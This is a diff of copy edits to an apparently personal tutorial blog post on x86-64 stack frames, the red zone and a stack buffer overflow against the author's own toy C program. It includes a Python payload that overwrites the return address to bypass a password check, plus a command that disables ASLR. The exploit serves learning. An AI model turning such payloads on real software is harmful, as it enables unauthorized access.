@@ -148,14 +148,14 @@ pushing `rbp` to the stack, setting `rbp` to the value of `rsp` and decrementing
 0x0000555555555148 <+4>:     sub    rsp,0x10
 ```
 
-Given that `main` has the local variables `n` (integer, 4 Bytes) and `c` (character, 1 Byte) I didn't really know why `rsp` was decremented by `0x10` (16).
+Given that `main` has the local variables `n` (integer, 4 Bytes) and `c` (character, 1 Byte) I didn't really understand `rsp` was decremented by `0x10` (16).
 
 A breakpoint is set at the beginning of the main function using `b main`.
-Then, the `gdb` command `n` ist used to execute the current command and go to the next instruction until reaching the `call` statement.
+Then, the `gdb` command `n` is used to execute the current instruction and move to the next one until reaching the `call` statement.
 
 Before executing it, the stack and a few interesting registers are inspected.
-In `gdb` you can print the value of a register using the command `p $<register>` (e.g. `p $rbp`, to view the basepointer).
-You can view memory using the command `x/<number-of-units><unit><output-format> $<register>` (e.g. `x/8bx $rsp` shows `8` bytes (`b`) in hexadecimal (`x`) format, starting at the address the stackpointer `rsp` points to).
+In `gdb`, you can print the value of a register using the command `p $<register>` (e.g. `p $rbp`, to view the base pointer).
+You can view memory using the command `x/<number-of-units><unit><output-format> $<register>` (e.g. `x/8bx $rsp` shows `8` bytes (`b`) in hexadecimal (`x`) format, starting at the address the stack pointer `rsp` points to).
 
 ---
 
@@ -173,7 +173,7 @@ $9 = (void *) 0x7fffffffda50
 $10 = (void *) 0x7fffffffda40
 ```
 
-Viewing the stack starting 8 bytes befor the current `rsp` value shows the following:
+Viewing the stack starting 8 bytes before the current `rsp` value shows this:
 ```asm {hl_lines=[2]}
 (gdb) x/24bx $rsp-8
 0x7fffffffda38: 0x00    0x00    0x00    0x00    0x00    0x00    0x00    0x00
@@ -181,12 +181,12 @@ Viewing the stack starting 8 bytes befor the current `rsp` value shows the follo
 0x7fffffffda48: 0x00    0x00    0x00    0x41    0x64    0x00    0x00    0x00
 ```
 
-As the next command that will be executed is a `call` command, the address of the next command should be pushed onto the stack (meaning `rsp` get's decremented by 8 bytes, as this is a 64-bit system, and then the address get's written).
+As the next command that will be executed is a `call` command, the address of the next command should be pushed onto the stack (meaning `rsp` gets decremented by 8 bytes, as this is a 64-bit system, and then the address gets written).
 The next instruction after the `call` statement is
 ```asm
 0x000055555555515c <+24>:    mov    eax,0x0
 ```
-. This means, as the current value of `rsp` is `0x7fffffffda40`, the 8 bytes `0x000055555555515c` should be written at the address `0x7fffffffda38` (the line highlighted above).
+This means, as the current value of `rsp` is `0x7fffffffda40`, the 8 bytes `0x000055555555515c` should be written to the address `0x7fffffffda38` (the line highlighted above).
 Luckily, this is actually what happened:
 ```asm {hl_lines=[2]}
 (gdb) x/24bx $rsp
@@ -230,14 +230,14 @@ program-flow.c:
 End of assembler dump.
 ```
 
-First, let's view the stack again, before performing the `push` command:
+First, let's view the stack again before executing the `push` instruction:
 ```asm
 (gdb) x/4gx $rsp-8
 0x7fffffffda30: 0x0000000000000000      0x000055555555515c
 0x7fffffffda40: 0x0000000000000000      0x0000006441000000
 ```
 
-Again, `rbp` is 8 bytes large, so theoretically, `rsp` should be decremented by 8 and then the current value of `rbp` written to the stack.
+Again, `rbp` is 8 bytes large, so, theoretically, `rsp` should be decremented by 8 and then the current value of `rbp` written to the stack.
 The location would be the first 8 bytes of zeroes in the above output.
 
 Current `rbp` value:
@@ -255,8 +255,8 @@ After running the instruction `push rbp`, this is what the stack looks like:
 
 #### Setting `rbp` to `rsp`
 
-This wasn't really that interesting.
-Here are the values before the instruction:
+This wasn't really exciting.
+Here are the values before executing the instruction:
 ```asm
 (gdb) p $rbp
 $23 = (void *) 0x7fffffffda50
@@ -272,7 +272,7 @@ $25 = (void *) 0x7fffffffda30
 
 #### Decrementing `rsp` to make space for local variables
 
-This was where the first discrepency between reality and lecture appeared.
+This was where the first discrepancy between reality and the lecture appeared.
 In the `main` function, the `rsp` value was decremented by `0x10`:
 ```asm
 11      int main() {
@@ -283,7 +283,7 @@ In the `main` function, the `rsp` value was decremented by `0x10`:
 12        int n = 100;
    0x000055555555514c <+8>:     mov    DWORD PTR [rbp-0x4],0x64
 ```
-This did not happen in `do_something`:
+This does not happen in `do_something`:
 ```asm
 4       int do_something() {
    0x0000555555555129 <+0>:     push   rbp
@@ -296,19 +296,19 @@ This did not happen in `do_something`:
 
 Why?
 I didn't know.
-Doing a bit of research lead me to what is known as the "red zone".
+Doing a bit of research led me to what is known as the "red zone"
 Apparently there's an optimization regarding the `rsp` pointer:
 "The 128 bytes below RSP are the red zone. Signal and interrupt handlers must not change them, so a function may keep data there that it does not need across a call, without moving RSP. A leaf function can keep its whole frame there." ([x86-64.net#the-red-zone](https://x86-64.net/abi/sysv-x86-64/#the-red-zone))
 
 A leaf function is just a function that doesn't have any function calls inside it.
-Through this mechanism, the decrementing of `rsp` at the beginning of a the execution of a leaf function and the incrementing of `rsp` at the end of the function is performed and 2 instructions saved.
+Through this mechanism, the decrementing of `rsp` at the beginning of the execution of a leaf function and the incrementing of `rsp` at the end of the function is avoided, saving two instructions.
 
 You can test this out yourself.
-Take the above program, but add another function call inside `do_something` and when you look at the assembly, you'll see that `rsp` get's decremented this time.
+Take the above program, but add another function call inside `do_something` and when you look at the assembly, you'll see that `rsp` gets decremented this time.
 
 ### Returning from a function
 
-Because of the above mentioned "red zone", the usually first step of setting `rsp` to `rbp` won't happen here.
+Because of the above-mentioned "red zone", the usual first step of setting `rsp` to `rbp` doesn't happen here.
 
 #### Restoring `rbp`
 
@@ -331,8 +331,8 @@ This is the state of the stack:
 0x7fffffffda40: 0x0000000000000000      0x0000006441000000
 ```
 
-As you can see, right now, the `rsp` value points to the value `0x00007fffffffda50`.
-Which means, that value should be written into `rsp` when executing the next instruction.
+As you can see, `rsp` currently points to the value `0x00007fffffffda50`.
+Which means, this value should be written into `rsp` when executing the next instruction.
 
 Here are the new register values after running the `pop rbp` command:
 ```asm
@@ -346,20 +346,20 @@ Both changed because, as `rsp` got incremented by 8 because of the `pop` operati
 
 #### Restoring `rip`
 
-In the state of the stack from above, `rsp` points to the value in the right column and second row: `0x000055555555515c`.
-To recall, this is the value of the instuction after the call statement in the `main` function:
+In the stack state shown above, `rsp` points to the value in the right column and second row: `0x000055555555515c`.
+As a reminder, this is the value of the instruction after the call statement in the `main` function:
 ```asm {hl_lines=[3]}
 15        do_something();
    0x0000555555555157 <+19>:    call   0x555555555129 <do_something>
    0x000055555555515c <+24>:    mov    eax,0x0
 ```
-The current value of the instruction poitner `rip` is:
+The current value of the instruction pointer `rip` is:
 ```asm
 (gdb) p $rip
 $39 = (void (*)()) 0x555555555143 <do_something+26>
 ```
 
-This is the `ret` statement in the `do_something` function:
+This is the `ret` instruction in the `do_something` function:
 ```asm
    0x0000555555555143 <+26>:    ret
 ```
@@ -369,32 +369,31 @@ After executing the instruction, here is the new value of `rip`:
 (gdb) p $rip
 $40 = (void (*)()) 0x55555555515c <main+24>
 ```
-All as expected.
 
 ### Learnings
 
-The stack pointer only get's decremented in non-leaf functions for optimization.
+The stack pointer only gets decremented in non-leaf functions for optimization.
 
-One thing remained unclear: Why did `rsp` get decremented by `0x10` in `main` when the local variables only amount to 5 bytes?
-After looking into it, the result is, that the stack pointer `rsp` always get's decremented by multiples of 16.
-Meaning, up to and including 16 bytes of local variables, `rsp` gets decremented by `0x10`, when adding another char to the variables, it get's decremented by `0x20` (32).
+One thing remained unclear: why did `rsp` get decremented by `0x10` in `main` when the local variables only amount to 5 bytes?
+After looking into it, I found that the stack pointer `rsp` always gets decremented by multiples of 16.
+Meaning, up to and including 16 bytes of local variables, `rsp` gets decremented by `0x10`, when adding another char to the variables, it gets decremented by `0x20` (32).
 
 ## Concept behind buffer overflows
 
 With a clearer understanding of how the stack and respective registers work next comes the theory behind the attack.
 
-The idea is this: There are certin functions in C that copy data from one location to another or read input from `stdin` into a variable.
-The target location is specified through an address.
+The idea is this: There are certain functions in C that copy data from one location to another or read input from `stdin` into a variable.
+The target location is specified by an address.
 Some of these functions do not verify if the given data is at most as many bytes large as the variable the address is pointing to is.
 
 If the given data is less than or equal to the size of the variable, all is fine.
-If the given data is greater than the variable, issues occur because the data that get's written will just overwrite what ever is at the location in memory.
+If the given data is greater than the variable, issues occur because the data that gets written will just overwrite what ever is at the location in memory.
 
-As I'm focusing on the stack, the things that can be overwritten are the everything that resides on the stack: other variables, but also control data such as the values of `rbp` pushed to the stack or the return address that will be popped into `rip` when returning from a function.
+As I'm focusing on the stack, the things that can be overwritten include everything that resides on the stack: other variables, but also control data such as the values of `rbp` pushed to the stack or the return address that will be popped into `rip` when returning from a function.
 
 ### Stack layout
 
-There is a structure to how variabels are located in the stack.
+There is a specific structure to how variables are arranged on the stack.
 Every variable that is defined inside a function is placed in decreasing memory address location.
 Take the following function:
 ```C
@@ -407,7 +406,7 @@ void some_function() {
 }
 ```
 When this function is called, a stackframe is created (meaning `rbp` and `rsp` are manipulated).
-As the `number` is first in the code, it's placed at the highest address of the three variables: `rbp-4`.
+As the `number` is declared first in the code, it's placed at the highest address of the three variables: `rbp-4`.
 After that comes an integer array `ints`, which will be placed at `rbp-20`.
 The elements of the array are in ascending order, meaning, the element at index `0`, `1`, `2` and `3` are located at `rbp-20`, `rbp-16`, `rbp-12` and `rbp-8` respectively.
 And after that comes a character `c` at `rbp-21`.
@@ -418,7 +417,7 @@ As these variables take up 21 Bytes, and `some_function` is not a leaf function,
 ### The attack in theory
 
 With that in mind, the idea of the attack is quite simple.
-When calling a function that doesn't verify it's input length, every value on the stack that comes before the given address can be overwritten.
+When calling a function that doesn't verify its input length, every value on the stack that comes before the given address can be overwritten.
 
 To test that out, I used the following program:
 ```C
@@ -447,24 +446,24 @@ int main() {
 ```
 
 The function `check_password` only contains a character array of size 16 and no other variables.
-The goal is to overwrite the value that will be popped into `rip` when reaching the return statement such that the program will continue at `granted` even though a invalid password was entered.
+The goal is to overwrite the value that will be popped into `rip` when reaching the return statement such that the program will continue at `granted` even though an invalid password was entered.
 
 So, what does the payload look like?
 
 `input` is of size 16.
-When entering text into `stdin`, the function `gets` reads until it finds a Null-Terminaotr (`\0`) or an `EOF`.
-The value that get's written into `input` also contains the `\0` at the end, so, as long as the input contains at most 15 characters, everything behaves as it's supposed to.
+When entering text via `stdin`, the function `gets` reads until it finds a null terminaotr (`\0`) or an `EOF`.
+The value that gets written into `input` also contains the `\0` at the end, so, as long as the input contains at most 15 characters, everything behaves as it's supposed to.
 
-When calling `check_password`, first, the address of the next instruction get's pushed onto the stack, which are 8 Bytes.
-After that, the current value of `rbp` is pushed, which are another 8 Bytes.
+When calling `check_password`, first, the address of the next instruction gets pushed onto the stack, which is 8 Bytes.
+After that, the current value of `rbp` is pushed, which adds another 8 Bytes.
 
-So, in order to get to the first Byte of the value that will be popped into `rip`, I have to enter 16 Bytes to get to the `rbp` value and then another 8 Bytes to get to the target address.
-There, I'd have to enter the address of the `granted` function.
-Something like this: `AAAA AAAA AAAA AAAA BBBB BBBB <address-of-granted>` (the spaces are just so that you can read it more easily)
+So, in order to get to the first byte of the value that will be popped into `rip`, I have to enter 16 bytes to get to the `rbp` value and then another 8 bytes to get to the target address.
+At that position, I'd have to enter the address of the `granted` function.
+Something like this: `AAAA AAAA AAAA AAAA BBBB BBBB <address-of-granted>`.
 
 #### Verifying theory
 
-Without knowing yet how to provide the address of `granted`, I wanted to check if the offset was correct.
+Without yet knowing how to provide the address of `granted`, I wanted to check if the offset was correct.
 This is the stack before entering the test-payload:
 ```asm
 (gdb) x/4gx $rsp
@@ -472,13 +471,13 @@ This is the stack before entering the test-payload:
 0x7fffffffda50: 0x00007fffffffda60      0x00005555555551d5
 ```
 
-At this situation `rbp` has the value `0x00007fffffffda50` and it's previous value was `0x00007fffffffda60`, as you can see by the value at that address.
+In this situation `rbp` has the value `0x00007fffffffda50` and its previous value was `0x00007fffffffda60`, as you can see by the value at that address.
 The address the program normally continues at is `0x00005555555551d5`.
 
-Antering 16 `A`'s (which is `0x41` in ASCII), should overwrite the entire first row of zeros.
+Entering 16 `A`'s (which is `0x41` in ASCII), should overwrite the entire first row of zeros.
 Then, 8 `B`'s (`0x42` ASCII) should overwrite the previous `rbp` value.
 After that, 8 `C`'s  (`0x43` ASCII) should overwrite the last 8 Bytes.
-So the "payload" is `AAAAAAAAAAAAAAAABBBBBBBBCCCCCCCC`.
+Therefore the "payload" is `AAAAAAAAAAAAAAAABBBBBBBBCCCCCCCC`.
 
 This is the stack after entering the string:
 ```asm
@@ -494,7 +493,7 @@ So, I now know how many characters to enter to overwrite the target address.
 ### Issues with ASLR
 
 I don't know the address of `granted`.
-I created a small C program that just prints the address of the two functions specified in it:
+I created a small C program that just prints the address of the two functions defined in it:
 ```C
 #include <stdio.h>
 
@@ -525,7 +524,7 @@ address of main: 0x562ddcc49155
 address of other: 0x562ddcc49139
 ```
 
-So, the addresses of functions are different from execution to execution.
+The addresses of functions are different from execution to execution.
 This is known as Address-Space Layout Randomization (ASLR).
 It's purpose is to prevent the thing I'm trying to do here....
 Luckily, it can be disabled:
@@ -533,7 +532,7 @@ Luckily, it can be disabled:
 echo 0 | sudo tee /proc/sys/kernel/randomize_va_space
 ```
 
-Now, I get constant addresses:
+Now I get consistent addresses:
 ```bash
 ./aslr-testing
 address of main: 0x555555555155
@@ -544,7 +543,7 @@ address of main: 0x555555555155
 address of other: 0x555555555139
 ```
 
-Don't forget to enable it after you're done:
+Don't forget to re-enable it after you're done:
 ```bash
 echo 2 | sudo tee /proc/sys/kernel/randomize_va_space
 ```
@@ -552,17 +551,17 @@ echo 2 | sudo tee /proc/sys/kernel/randomize_va_space
 ### How do I provide valid addresses as input?
 
 Earlier, when talking about the theory, I said that the payload is something like `AAAA AAAA AAAA AAAA BBBB <address-of-granted>`.
-The issue with this is the following: Every character entered into `stdin` is represented as a single Byte.
-This means, I can't jus enter the address of the `granted` function like this: `AAAA AAAA AAAA AAAA BBBB 5555555551b1`, as the last sequence of numbers are 12 characters, so 12 Byte, but addresses are only 8 Byte.
+The issue with this approach is the following: Every character entered into `stdin` is represented as a single byte.
+This means that I can't just enter the address of the `granted` function like this: `AAAA AAAA AAAA AAAA BBBB 5555555551b1`, because the last sequence of numbers consists of 12 characters, so 12 Byte, but addresses are only 8 Byte.
 
-Further more, the encoding of those characters doesn't respond to the actual character.
+Furthermore, the encoding of those characters doesn't respond to the actual character.
 Meaning, the character `5` is actually `0x35` (ASCII).
 
-Trying to construct the encoding through ASCII characters, leads to `0x55` being `U`, `0x51` being `Q` and `0xb1` doesn't exist because ASCII only goes up to 127.
+Trying to construct the address using ASCII characters leads to `0x55` being `U`, `0x51` being `Q` and `0xb1` doesn't exist because ASCII only goes up to 127.
 
 So, the next question is this: How do I provide a valid address as input via `stdin`?
 
-Addresses are 64 Bit unsigned integers.
+Addresses are 64-bit unsigned integers.
 So the actual question is: how do I enter a 64-bit unsigned integer?
 
 This can actually be done using Python:
@@ -574,7 +573,7 @@ address = struct.pack("<Q", 0x5555555551b1)
 sys.stdout.buffer.write(address)
 ```
 
-Here, the "`<`" means, that it is Little-Endian encoding and the "`Q`" means thta it's an unsigned 64-bit integer.
+Here, the `<` means, that it is little-endian encoding and the `Q` means that it's an unsigned 64-bit integer.
 Executing this leads to a weird non-printable character and then the manually identified `Q` and `U`'s
 ```bash
 $ python3 print-address.py
@@ -583,7 +582,7 @@ $ python3 print-address.py
 
 ### A working exploit
 
-The current script for printing a valid address needs to me modified in order to print the entire payload.
+The current script for printing a valid address needs to be modified in order to print the entire payload.
 Basically, just adding 24 Bytes as a prefix to get to the target address:
 ```py
 import sys
@@ -595,10 +594,8 @@ address = struct.pack("<Q", 0x5555555551b1)
 sys.stdout.buffer.write(padding + address)
 ```
 
-Then, I need a way of using the generated output and not printing it to the terminal but feeding it as input into the c program.
-This can be done using pipes.
-
-First test:
+Next, I need a way to use the generated output as input for the C program instead of printing it to the terminal.
+This can be done using pipes:
 ```bash
 $ python3 payload_generator.py | ./buffer-overflow-rip
 
@@ -608,11 +605,11 @@ zsh: segmentation fault  ./buffer-overflow-rip
 ```
 
 Looks like it worked!
-Though the output is not that nice, as the print statement of `Welcome!` is after the `Enter password:` prompt.
+Though the output is not particularly nice, as the print statement of `Welcome!` appears after the `Enter password:` prompt.
 I don't mind.
 
-This does result in `buffer-overflow-rip` failing because of a segmentation fault....
+This causes `buffer-overflow-rip` to fail because of a segmentation fault....
 This is the case because we forced it to jump into the `granted` function.
-When that function is done, it returns and executes the regular operations of popping the stack value into `rbp` (which now are a bunch invalid bytes).
+When that function is done, it returns and executes the regular operations of popping the stack value into `rbp` (which are now a bunch of invalid bytes).
 Then, it would pop the next value into `rip` which results in it jumping to some location it's not supposed to be.
 
